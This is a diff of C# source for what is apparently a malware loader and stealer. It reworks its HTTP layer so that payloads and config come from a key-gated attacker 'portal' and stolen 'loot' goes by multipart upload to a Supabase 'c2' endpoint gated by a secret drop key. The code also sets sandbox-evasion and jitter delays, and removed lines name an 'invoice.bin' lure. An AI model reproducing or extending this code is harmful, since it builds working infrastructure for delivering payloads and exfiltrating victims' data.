@@ -1,5 +1,6 @@
 // Shared build config + HTTP layer.
-// @@BASE@@, @@PUB@@, @@KEY@@ are substituted from config.env by build.sh.
+// @@BASE@@ = portal (payload host), @@PAGE@@ = portal page key,
+// @@UP@@/@@PUB@@/@@KEY@@ = Supabase loot ingest.
 using System;
 using System.Collections.Generic;
 using System.IO;
@@ -9,14 +10,15 @@ using System.Text;
 using System.Threading;
 
 static class C {
-    public const string Base = "@@BASE@@";   // .../functions/v1/c2
-    public const string Pub  = "@@PUB@@";    // publishable key (public)
+    public const string Base = "@@BASE@@";   // https://<portal-host> - payload only
+    public const string Page = "@@PAGE@@";   // ?k= on every portal request
+    public const string Up   = "@@UP@@";     // .../functions/v1/c2 - loot only
+    public const string Pub  = "@@PUB@@";    // publishable key
     public const string Key  = "@@KEY@@";    // X-Drop-Key (secret)
 
-    public const string ObjP   = "p.bin";
-    public const string ObjS   = "setup.bin";
-    public const string ObjIso = "invoice.bin";
-    public const string ObjCfg = "cfg";
+    public const string PathP   = "/p";
+    public const string PathS   = "/s";
+    public const string PathCfg = "/cfg";
 
     public const int JitterMs  = 30000;
     public const int SandboxMs = 90000;
@@ -41,16 +43,32 @@ static class H {
         try { ServicePointManager.DefaultConnectionLimit = 8; } catch { }
     }
 
-    static HttpWebRequest Req(string path, int timeout) {
-        HttpWebRequest r = (HttpWebRequest)WebRequest.Create(C.Base + path);
+    static string Slash(string p) {
+        return p.Length > 0 && p[0] == '/' ? p : "/" + p;
+    }
+
+    // Payload: portal host, gated by the page key in the query string.
+    static HttpWebRequest Pull(string path, int timeout) {
+        string q = C.Page.Length > 0 ? "?k=" + Uri.EscapeDataString(C.Page) : "";
+        HttpWebRequest r = (HttpWebRequest)WebRequest.Create(C.Base + Slash(path) + q);
         r.UserAgent = C.UA;
         r.Timeout = timeout;
         r.ReadWriteTimeout = timeout;
         r.KeepAlive = false;
         r.Proxy = null;
         r.AllowAutoRedirect = true;
-        // apikey gets past the gateway; Authorization is belt-and-braces for the
-        // case where verify_jwt gets flipped back on. Neither is the gate - that is X-Drop-Key.
+        return r;
+    }
+
+    // Loot: Supabase. apikey clears the gateway, X-Drop-Key is the gate.
+    static HttpWebRequest Loot(string path, int timeout) {
+        HttpWebRequest r = (HttpWebRequest)WebRequest.Create(C.Up + Slash(path));
+        r.UserAgent = C.UA;
+        r.Timeout = timeout;
+        r.ReadWriteTimeout = timeout;
+        r.KeepAlive = false;
+        r.Proxy = null;
+        r.AllowAutoRedirect = true;
         if (C.Pub.Length > 0) {
             r.Headers.Add("apikey", C.Pub);
             r.Headers.Add("Authorization", "Bearer " + C.Pub);
@@ -59,10 +77,10 @@ static class H {
         return r;
     }
 
-    public static byte[] Get(string name) {
+    public static byte[] Get(string path) {
         for (int i = 0; i < 3; i++) {
             try {
-                HttpWebRequest r = Req("/" + name, 60000);
+                HttpWebRequest r = Pull(path, 60000);
                 using (HttpWebResponse resp = (HttpWebResponse)r.GetResponse())
                 using (Stream s = resp.GetResponseStream())
                 using (MemoryStream ms = new MemoryStream()) {
@@ -100,7 +118,7 @@ static class H {
         for (int attempt = 0; attempt < 3; attempt++) {
             try {
                 string b = "----" + Guid.NewGuid().ToString("N");
-                HttpWebRequest r = Req("/up", 180000);
+                HttpWebRequest r = Loot("/up", 180000);
                 r.Method = "POST";
                 r.ContentType = "multipart/form-data; boundary=" + b;
 
@@ -125,7 +143,7 @@ static class H {
 
     public static Dictionary<string, string> Cfg() {
         Dictionary<string, string> d = new Dictionary<string, string>(StringComparer.OrdinalIgnoreCase);
-        byte[] raw = Get(C.ObjCfg);
+        byte[] raw = Get(C.PathCfg);
         if (raw == null) return d;
         foreach (string line in Encoding.UTF8.GetString(raw).Split('\n')) {
             string l = line.Trim();
